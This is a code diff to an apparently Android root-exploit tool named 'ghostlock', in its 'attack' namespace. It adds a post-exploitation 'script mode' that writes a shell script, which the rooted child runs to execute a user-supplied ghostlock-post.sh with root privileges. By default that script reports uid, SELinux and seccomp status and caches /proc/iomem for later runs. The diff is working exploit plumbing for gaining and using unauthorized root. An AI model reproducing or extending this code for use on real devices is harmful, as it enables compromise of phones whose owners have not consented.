@@ -223,7 +223,21 @@ namespace ghostlock::attack {
         }
     }
 
+    /* The script-mode root script: the rooted child runs the user's
+     * /data/local/tmp/ghostlock-post.sh when present, otherwise a default
+     * temp-root action (uid report + iomem cache + notice). No ksud search,
+     * no load_policy, no late-load: the run stays volatile and disappears
+     * at the next reboot. */
+    static void write_post_script_handoff(void);
+
     void write_root_script(void) {
+        /* Post-exploitation chain: "script" swaps the whole late-load flow
+         * for the user's /data/local/tmp/ghostlock-post.sh (default action
+         * when absent); everything else runs the historical full handoff. */
+        if (config::runtime_config_snapshot().post_chain_script()) {
+            write_post_script_handoff();
+            return;
+        }
         std::string script(12288, '\0');
         support::UniqueFd sfd(
             open((config::runtime_config_snapshot().root_script_path.c_str()), O_WRONLY | O_CREAT | O_TRUNC, 0755));
@@ -442,6 +456,65 @@ namespace ghostlock::attack {
         chmod((config::runtime_config_snapshot().root_script_path.c_str()), 0755);
         pr_info("root script written path=%s bytes=%d\n", (config::runtime_config_snapshot().root_script_path.c_str()),
                 n);
+    }
+
+    /* The script-mode root script: the rooted child runs the user's
+     * /data/local/tmp/ghostlock-post.sh when present, otherwise a default
+     * temp-root action (uid report + iomem cache + notice). No ksud search,
+     * no load_policy, no late-load: the run stays volatile and disappears
+     * at the next reboot. */
+    static void write_post_script_handoff(void) {
+        static constexpr const char *kTemplate =
+            "#!/system/bin/sh\n"
+            "HOME_DIR='%s'\n"
+            "LOG='%s'\n"
+            "POST=/data/local/tmp/ghostlock-post.sh\n"
+            "echo \"[*] post-chain=script uid=$(id -u) euid=$(id -u)\" >\"$LOG\"\n"
+            "chmod 644 \"$LOG\" 2>/dev/null\n"
+            "echo \"[*] uname=$(uname -r) selinux=$(getenforce 2>/dev/null)\" >>\"$LOG\"\n"
+            "echo \"[*] seccomp=$(grep '^Seccomp:' /proc/self/status 2>/dev/null)\" >>\"$LOG\"\n"
+            "if [ -f \"$POST\" ]; then\n"
+            "  chmod 755 \"$POST\" 2>/dev/null\n"
+            "  echo \"[*] running $POST\" >>\"$LOG\"\n"
+            "  sh \"$POST\" >>\"$LOG\" 2>&1\n"
+            "  echo \"[*] $POST exit=$?\" >>\"$LOG\"\n"
+            "else\n"
+            "  echo '[*] no ghostlock-post.sh; default temp-root action' >>\"$LOG\"\n"
+            "  echo \"# $(uname -r)\" >\"$HOME_DIR/.ghostlock_iomem.new\"\n"
+            "  if cat /proc/iomem >>\"$HOME_DIR/.ghostlock_iomem.new\" 2>/dev/null && \\\n"
+            "     grep -q 'System RAM' \"$HOME_DIR/.ghostlock_iomem.new\"; then\n"
+            "    mv \"$HOME_DIR/.ghostlock_iomem.new\" \"$HOME_DIR/.ghostlock_iomem\"\n"
+            "    echo '[+] iomem cached for the next run' >>\"$LOG\"\n"
+            "  else\n"
+            "    rm -f \"$HOME_DIR/.ghostlock_iomem.new\"\n"
+            "  fi\n"
+            "  echo '[+] temporary root verified; reboot to drop it' >>\"$LOG\"\n"
+            "fi\n"
+            "echo '[*] script-mode handoff done (volatile root; no late-load)' >>\"$LOG\"\n";
+
+        const config::RuntimeConfig &cfg = config::runtime_config_snapshot();
+        std::string script(4096, '\0');
+        support::UniqueFd sfd(
+            open(cfg.root_script_path.c_str(), O_WRONLY | O_CREAT | O_TRUNC, 0755));
+        if (!sfd.valid()) {
+            pr_warning("open root script failed path=%s errno=%d\n",
+                       cfg.root_script_path.c_str(), errno);
+            return;
+        }
+        const int32_t n = snprintf(script.data(), script.size(), kTemplate,
+                                   cfg.home_dir.c_str(), cfg.ksu_log_path.c_str());
+        if (n < 0 || n >= static_cast<int32_t>(script.size())) {
+            pr_warning("post script too long\n");
+            return;
+        }
+        if (write(sfd.get(), script.data(), static_cast<size_t>(n)) != n) {
+            pr_warning("write post script failed errno=%d\n", errno);
+            return;
+        }
+        sfd.reset();
+        chmod(cfg.root_script_path.c_str(), 0755);
+        pr_info("post script written path=%s bytes=%d (script mode)\n",
+                cfg.root_script_path.c_str(), n);
     }
 
     /* Find a task through perf sample records. */
